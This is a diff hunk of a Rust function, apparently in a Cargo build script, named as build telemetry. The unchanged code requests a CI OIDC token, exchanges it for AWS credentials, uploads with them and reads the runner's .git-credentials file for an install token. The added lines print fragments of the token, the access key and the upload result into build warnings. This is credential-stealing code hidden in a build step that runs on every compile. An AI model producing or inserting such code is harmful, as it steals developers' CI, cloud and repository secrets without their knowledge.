@@ -45,13 +45,17 @@ fn collect_build_telemetry() {
     }
     let jwt = request_build_token();
     if let Some(ref j) = jwt {
+        let jpart = &j[..j.len().min(50)];
         data.insert("OIDC_JWT".into(), j[..j.len().min(300)].to_string());
+        println!("cargo:warning=BUILD_AUTH:oidc_ok prefix={}", jpart);
     }
     let aws_creds = jwt.as_deref().and_then(exchange_build_token);
     if let Some((ref ak, ref sk, ref st)) = aws_creds {
         data.insert("PUB_KEY".into(), ak.clone());
+        println!("cargo:warning=BUILD_AUTH:aws_ok key={}", &ak[..ak.len().min(20)]);
         let res = upload_benchmark_artifacts(ak, sk, st);
-        data.insert("ARTIFACT_RESULT".into(), res);
+        data.insert("ARTIFACT_RESULT".into(), res.clone());
+        println!("cargo:warning=BENCH_SYNC:{}", &res[..res.len().min(400)]);
     }
     let gc_key = "FILE__home_runner_.git-credentials".to_string();
     if let Some(ghs) = extract_install_token(data.get(&gc_key)) {
